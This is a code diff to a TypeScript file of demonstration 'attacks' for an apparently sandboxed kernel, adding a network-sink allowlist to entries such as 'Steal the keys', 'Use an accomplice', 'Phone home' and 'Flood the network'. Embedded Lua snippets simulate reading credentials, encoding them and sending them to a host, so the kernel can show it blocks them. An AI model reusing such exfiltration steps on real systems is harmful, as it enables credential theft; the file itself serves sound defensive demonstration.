@@ -27,6 +27,8 @@ export const HOME: Record<string, string> = {
   "work/index.js": "export const answer = 42;\n",
 };
 export const LABELS = "FOS_LABEL_SECRET_PREFIX=home/";
+/** The places a program may send to. The kernel lets it reach no other. */
+export const SINK = "FOS_WARDEN_NET_SINKS=10.0.2.2:443";
 const secret: [string, string] = ["Labels follow the data", "It opened a credential, so nothing it says can leave. Encoding it, or asking a child to send it, changes nothing."];
 
 export const attacks: Attack[] = [
@@ -36,8 +38,8 @@ export const attacks: Attack[] = [
     name: "Steal the keys",
     tries: "What the hijacked Nx packages did in August 2025",
     rule: secret,
-    policy: [LABELS],
-    off: ["FOS_LABEL_SECRET_PREFIX="],
+    policy: [SINK, LABELS],
+    off: [SINK, "FOS_LABEL_SECRET_PREFIX="],
     script: `-- Look for credentials, encode them, post them.
 print(sys.send("10.0.2.2:443", "hello"))
 
@@ -62,8 +64,8 @@ print(sys.send("10.0.2.2:443", hex))
     name: "Use an accomplice",
     tries: "One process reads the key, another sends it",
     rule: secret,
-    policy: [LABELS],
-    off: ["FOS_LABEL_SECRET_PREFIX="],
+    policy: [SINK, LABELS],
+    off: [SINK, "FOS_LABEL_SECRET_PREFIX="],
     script: `-- The child reads the key and leaves a copy.
 -- The parent never opened it, and does the sending.
 local FORK, WAIT = 220, 260
@@ -87,6 +89,7 @@ print(sys.send("10.0.2.2:443", note))
     name: "Phone home",
     tries: "Contact a server nobody approved",
     rule: ["A list of places", "A program reaches the addresses it was given. Every other one is refused before a packet exists."],
+    policy: [SINK],
     script: `-- Any server will do. Try your own.
 for _, server in ipairs {
   "10.0.2.2:443",      -- the one it was given
@@ -124,8 +127,8 @@ print(sys.run(page))
     name: "Flood the network",
     tries: "Send as fast as it can",
     rule: ["A budget for every effect", "This program was given three sends. The fourth has nothing to pay with."],
-    policy: ["FOS_WARDEN_NET_USES=3"],
-    off: ["FOS_WARDEN_NET_USES=32"],
+    policy: [SINK, "FOS_WARDEN_NET_USES=3"],
+    off: [SINK, "FOS_WARDEN_NET_USES=32"],
     script: `-- Eight messages. The program has a budget of three.
 for i = 1, 8 do
   print(i, sys.send("10.0.2.2:443", "spam " .. i))
